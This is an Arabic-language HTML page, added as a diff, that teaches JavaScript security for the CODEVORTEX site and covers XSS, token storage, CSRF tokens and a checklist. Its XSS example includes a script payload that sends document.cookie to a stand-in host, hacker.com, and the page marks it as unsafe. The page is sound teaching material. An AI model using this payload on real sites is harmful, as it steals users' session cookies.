@@ -1,0 +1,166 @@
+ <!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>أمن تطبيقات JS | CODEVORTEX</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;700;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-obsidian: #020408;
+            --danger-red: #ff3e3e;
+            --secure-green: #2ecc71;
+            --card-gray: #0b0e14;
+            --text-silver: #e6edf3;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Cairo', sans-serif; }
+        body { 
+            background: var(--bg-obsidian); 
+            color: var(--text-silver); 
+            line-height: 1.8; 
+            overflow-x: hidden;
+            background-image: repeating-linear-gradient(rgba(255, 62, 62, 0.01) 0px, rgba(255, 62, 62, 0.01) 1px, transparent 1px, transparent 20px);
+        }
+
+        /* Red Alert Progress Bar */
+        #progress-container { position: fixed; top: 0; width: 100%; height: 4px; background: rgba(0,0,0,0.5); z-index: 2000; }
+        #progress-line { height: 100%; background: var(--danger-red); width: 0%; box-shadow: 0 0 15px var(--danger-red); }
+
+        nav { 
+            position: fixed; top: 0; width: 100%; padding: 15px 8%; 
+            background: rgba(2, 4, 8, 0.95); backdrop-filter: blur(10px); 
+            display: flex; justify-content: space-between; border-bottom: 2px solid var(--danger-red); z-index: 1000; 
+        }
+        .logo { font-weight: 900; font-size: 1.8rem; text-decoration: none; color: #fff; }
+        .logo span { color: var(--danger-red); }
+
+        /* Security Header */
+        .security-header { 
+            height: 50vh; display: flex; flex-direction: column; justify-content: center; align-items: center; 
+            text-align: center; border-bottom: 1px solid rgba(255,62,62,0.1);
+        }
+        .security-header h1 { font-size: clamp(2rem, 5vw, 3.5rem); font-weight: 900; color: var(--danger-red); text-shadow: 0 0 20px rgba(255,62,62,0.3); }
+
+        .container { max-width: 900px; margin: 60px auto; padding: 0 20px; }
+        
+        .article-card { 
+            background: var(--card-gray); border: 1px solid #1c2128; 
+            border-radius: 20px; padding: 50px; box-shadow: 0 30px 60px rgba(0,0,0,0.5);
+        }
+
+        h2 { color: var(--danger-red); font-size: 2rem; margin: 40px 0 20px; border-right: 4px solid var(--danger-red); padding-right: 15px; }
+        p { font-size: 1.2rem; color: #8b949e; margin-bottom: 25px; }
+
+        .warning-box { 
+            background: rgba(255, 62, 62, 0.05); border: 1px solid var(--danger-red); 
+            padding: 25px; border-radius: 12px; margin: 30px 0; color: var(--danger-red);
+            font-weight: bold; position: relative;
+        }
+
+        /* Terminal Style Code */
+        .terminal-window { 
+            background: #000; border-radius: 10px; margin: 35px 0; border: 1px solid #333; overflow: hidden;
+        }
+        .terminal-header { background: #1c2128; padding: 10px 20px; font-size: 0.8rem; color: #8b949e; display: flex; justify-content: space-between; }
+        pre { padding: 25px; overflow-x: auto; font-family: 'Consolas', monospace; direction: ltr; font-size: 1.1rem; color: #2ecc71; }
+
+        .secure-tip { 
+            border: 1px solid var(--secure-green); background: rgba(46, 204, 113, 0.05);
+            padding: 20px; border-radius: 12px; margin: 30px 0; color: var(--secure-green);
+        }
+
+        footer { text-align: center; padding: 40px; color: #444; border-top: 1px solid #111; }
+
+        @media (max-width: 768px) { .article-card { padding: 25px; } }
+    </style>
+</head>
+<body>
+
+    <div id="progress-container"><div id="progress-line"></div></div>
+
+    <nav>
+        <a href="index.html" class="logo">CODE<span>VORTEX</span></a>
+        <div style="font-size: 0.8rem; letter-spacing: 2px;">CYBER SECURITY UNIT</div>
+    </nav>
+
+    <header class="security-header">
+        <div style="margin-bottom: 15px; letter-spacing: 5px; color: #666;">SECURE PROTOCOL 2026</div>
+        <h1>درع الحماية للجافا سكريبت</h1>
+        <p style="margin-top: 20px; color: #666;">كيف تحمي تطبيقاتك من الاختراق وتسريب البيانات؟</p>
+    </header>
+
+    <main class="container">
+        <article class="article-card">
+            <p>في عصر التحول الرقمي، المبرمج الذي لا يهتم بالأمان هو مبرمج يضع مشروعه في خطر محقق. الجافا سكريبت قوية جداً، ولكنها أيضاً هدف مفضل للهجمات إذا لم يتم تأمينها بشكل صحيح. في **CODEVORTEX**، نؤمن أن الأمان يبدأ من أول سطر كود تكتبه.</p>
+
+            <h2>ثغرة الـ XSS (الكابوس الأكبر)</h2>
+            <p>ثغرة **Cross-Site Scripting** تحدث عندما ينجح المخترق في حقن كود جافا سكريبت خبيث داخل موقعك. إذا كنت تعرض أسماء المستخدمين أو تعليقاتهم دون تنظيف البيانات، فأنت تفتح الباب لسرقة الـ Cookies والبيانات الحساسة.</p>
+
+            <div class="warning-box">
+                ⚠️ تحذير: استخدام `.innerHTML` لعرض بيانات من المستخدم هو أسرع طريق لاختراق موقعك!
+            </div>
+
+            <div class="terminal-window">
+                <div class="terminal-header"><span>security_fix.js</span><span>VortexOS v1.0</span></div>
+                <pre><code>// ❌ كود كارثي (غير آمن)
+const userComment = "&lt;script&gt;fetch('hacker.com?key='+document.cookie)&lt;/script&gt;";
+document.getElementById('display').innerHTML = userComment;
+
+// ✅ الكود المؤمن (التعامل مع النصوص فقط)
+document.getElementById('display').innerText = userComment; </code></pre>
+            </div>
+
+            <h2>تأمين تخزين البيانات (LocalStorage)</h2>
+            <p>الكثير من المبرمجين يرتكبون خطأ فادحاً بتخزين "Tokens" أو كلمات مرور داخل الـ LocalStorage. تذكر دائماً أن أي كود JS في المتصفح يمكنه قراءتها. استخدم **HttpOnly Cookies** لتخزين البيانات الحساسة لأنها لا يمكن الوصول إليها عبر الجافا سكريبت.</p>
+
+            <div class="secure-tip">
+                <strong>✅ نصيحة CODEVORTEX:</strong> استخدم دائماً رؤوس الأمان (Security Headers) مثل **Content Security Policy (CSP)** لتحديد النطاقات المسموح لها بتنفيذ سكربتات في موقعك.
+            </div>
+
+            <h2>حماية الـ API من هجمات الـ CSRF</h2>
+            <p>هجمات الـ **Cross-Site Request Forgery** تعتمد على إجبار المستخدم على تنفيذ طلبات غير مرغوب فيها في تطبيقك وهو مسجل الدخول. تأكد دائماً من استخدام **CSRF Tokens** للتحقق من أن الطلب قادم من موقعك الحقيقي وليس من صفحة وهمية.</p>
+
+            <div class="terminal-window">
+                <div class="terminal-header"><span>api_protection.js</span></div>
+                <pre><code>// التأكد من وجود التوكن في كل طلب
+fetch('/api/update-profile', {
+    method: 'POST',
+    headers: {
+        'CSRF-Token': 'vortex_secure_99x2',
+        'Content-Type': 'application/json'
+    },
+    body: JSON.stringify({ bio: "New Bio" })
+});</code></pre>
+            </div>
+
+            <blockquote>
+                "الأمان ليس منتجاً تشتريه، بل هو عملية مستمرة وثقافة يجب أن تتبناها في كل حرف تكتبه."
+            </blockquote>
+
+            <div style="margin-top: 50px; padding: 30px; border: 1px solid #222; border-radius: 15px;">
+                <h3 style="color: var(--danger-red); margin-bottom: 15px;">قائمة التحقق الأمنية (Checklist):</h3>
+                <ul style="list-style: none; color: #8b949e;">
+                    <li>• تنظيف (Sanitize) كل مدخلات المستخدم.</li>
+                    <li>• استخدام HTTPS في كل مكان.</li>
+                    <li>• عدم تخزين بيانات حساسة في LocalStorage.</li>
+                    <li>• تحديث المكتبات (Packages) باستمرار لتجنب الثغرات المكتشفة.</li>
+                </ul>
+            </div>
+        </article>
+
+        <footer>
+            &copy; 2026 CODEVORTEX - SECURITY UNIT | ALL RIGHTS RESERVED
+        </footer>
+    </main>
+
+    <script>
+        window.onscroll = function() {
+            let winScroll = document.body.scrollTop || document.documentElement.scrollTop;
+            let height = document.documentElement.scrollHeight - document.documentElement.clientHeight;
+            let scrolled = (winScroll / height) * 100;
+            document.getElementById("progress-line").style.width = scrolled + "%";
+        };
+    </script>
+</body>
+</html>
